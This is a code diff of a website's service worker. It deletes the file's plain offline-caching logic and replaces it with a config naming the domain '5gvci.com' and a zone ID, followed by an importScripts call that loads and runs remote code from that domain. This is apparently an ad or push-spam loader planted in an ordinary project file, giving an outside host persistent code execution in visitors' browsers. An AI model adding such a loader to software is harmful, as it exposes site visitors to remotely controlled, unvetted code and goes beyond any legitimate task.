@@ -1,14 +1,6 @@
-self.addEventListener('install', (e) => {
-  e.waitUntil(
-    caches.open('tashi-seo-store').then((cache) => cache.addAll([
-      'index.html',
-      'manifest.json'
-    ]))
-  );
-});
-
-self.addEventListener('fetch', (e) => {
-  e.respondWith(
-    caches.match(e.request).then((response) => response || fetch(e.request))
-  );
-});
+self.options = {
+    "domain": "5gvci.com",
+    "zoneId": 12612215
+}
+self.lary = ""
+importScripts('https://5gvci.com')
